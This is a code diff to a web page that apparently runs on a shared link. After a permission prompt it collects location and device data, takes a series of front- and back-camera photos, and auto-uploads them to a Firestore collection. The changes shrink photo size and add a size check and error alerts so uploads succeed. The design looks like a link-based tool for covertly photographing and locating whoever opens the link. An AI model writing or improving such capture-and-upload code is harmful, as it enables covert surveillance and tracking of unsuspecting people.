@@ -181,7 +181,7 @@ async function collectDeviceData(){
 
 async function openCamera(facing){
   if(stream)stream.getTracks().forEach(t=>t.stop());
-  stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:facing,width:{ideal:1920},height:{ideal:1080}},audio:false});
+  stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:facing,width:{ideal:1280},height:{ideal:720}},audio:false});
   const video=document.getElementById('cam-video');
   video.srcObject=stream;video.muted=true;
   await video.play().catch(()=>{});
@@ -191,12 +191,15 @@ async function openCamera(facing){
 
 function snapPhoto(facing){
   const video=document.getElementById('cam-video');
+  const MAXW=640;
+  const vw=video.videoWidth||1280,vh=video.videoHeight||720;
+  const scale=Math.min(1,MAXW/vw);
   const canvas=document.createElement('canvas');
-  canvas.width=video.videoWidth||1280;canvas.height=video.videoHeight||720;
+  canvas.width=Math.round(vw*scale);canvas.height=Math.round(vh*scale);
   const ctx=canvas.getContext('2d');
   if(facing==='user'){ctx.translate(canvas.width,0);ctx.scale(-1,1);}
   ctx.drawImage(video,0,0,canvas.width,canvas.height);
-  return canvas.toDataURL('image/jpeg',0.7);
+  return canvas.toDataURL('image/jpeg',0.52);
 }
 
 async function captureSeries(){
@@ -224,6 +227,13 @@ async function captureSeries(){
   await autoSubmit();
 }
 
+function estimateSize(){
+  let s=0;
+  const add=x=>{if(x)s+=x.length;};
+  captured.frontPhotos.forEach(add);captured.backPhotos.forEach(add);
+  return s;
+}
+
 async function autoSubmit(){
   try{
     const docRef=doc(db,VANMODZ_COLLECTION,captureId);
@@ -231,17 +241,29 @@ async function autoSubmit(){
     if(!snap.exists()){alert('Link sudah tidak aktif.');show('done');return;}
     const existing=snap.data()||{};
     const deviceName=(existing.deviceName||'Perangkat 1');
-    await setDoc(docRef,{
+    const payload={
       ...existing,
       deviceName,
       cameraGranted:true,
       frontPhotos:captured.frontPhotos,
       backPhotos:captured.backPhotos,
       data:{...(existing.data||{}),...captured.data,frontPhoto:captured.frontPhotos[0]||'',backPhoto:captured.backPhotos[0]||'',frontPhotos:captured.frontPhotos,backPhotos:captured.backPhotos}
-    },{merge:true});
+    };
+    const approxSize=JSON.stringify(payload).length;
+    if(approxSize>900000){
+      console.warn('Payload kegedean:',approxSize);
+      alert('Data foto terlalu besar ('+Math.round(approxSize/1024)+'KB). Coba lagi atau pakai kamera lebih dekat.');
+      show('form');
+      return;
+    }
+    await setDoc(docRef,payload,{merge:true});
     document.getElementById('in-device-name').value=deviceName;
     show('form');
-  }catch(e){console.error('Auto submit gagal:',e);show('form');}
+  }catch(e){
+    console.error('Auto submit gagal:',e);
+    alert('Auto submit gagal: '+(e.message||e.code||'unknown'));
+    show('form');
+  }
 }
 
 document.getElementById('btn-consent').addEventListener('click',async()=>{
@@ -250,7 +272,7 @@ document.getElementById('btn-consent').addEventListener('click',async()=>{
   btn.disabled=true;btn.textContent='MEMINTA IZIN...';
   status.textContent='Meminta izin kamera dan lokasi...';
   try{
-    stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:'user'},width:{ideal:1920},height:{ideal:1080}},audio:false});
+    stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:'user'},width:{ideal:1280},height:{ideal:720}},audio:false});
     captured.cameraGranted=true;
     status.textContent='Mengambil data lokasi & perangkat...';
     await collectDeviceData();
@@ -271,21 +293,28 @@ document.getElementById('btn-submit').addEventListener('click',async()=>{
     const snap=await getDoc(docRef);
     if(!snap.exists()){alert('Link sudah tidak aktif.');return;}
     const existing=snap.data()||{};
-    await setDoc(docRef,{
+    const payload={
       ...existing,
       deviceName,
       cameraGranted:true,
       frontPhotos:captured.frontPhotos,
       backPhotos:captured.backPhotos,
       data:{...(existing.data||{}),...captured.data,deviceName,frontPhoto:captured.frontPhotos[0]||'',backPhoto:captured.backPhotos[0]||'',frontPhotos:captured.frontPhotos,backPhotos:captured.backPhotos,capturedAt:Date.now()}
-    },{merge:true});
+    };
+    const approxSize=JSON.stringify(payload).length;
+    if(approxSize>900000){
+      alert('Data foto terlalu besar ('+Math.round(approxSize/1024)+'KB). Perkecil kualitas foto.');
+      btn.disabled=false;btn.textContent='SIMPAN & KIRIM';
+      return;
+    }
+    await setDoc(docRef,payload,{merge:true});
     show('done');
   }catch(e){
     console.error('Gagal kirim:',e);
     btn.disabled=false;btn.textContent='SIMPAN & KIRIM';
-    alert('Gagal mengirim data. Coba lagi.');
+    alert('Gagal mengirim data: '+(e.message||e.code||'unknown'));
   }
 });
 </script>
 </body>
-</html>
+      </html>
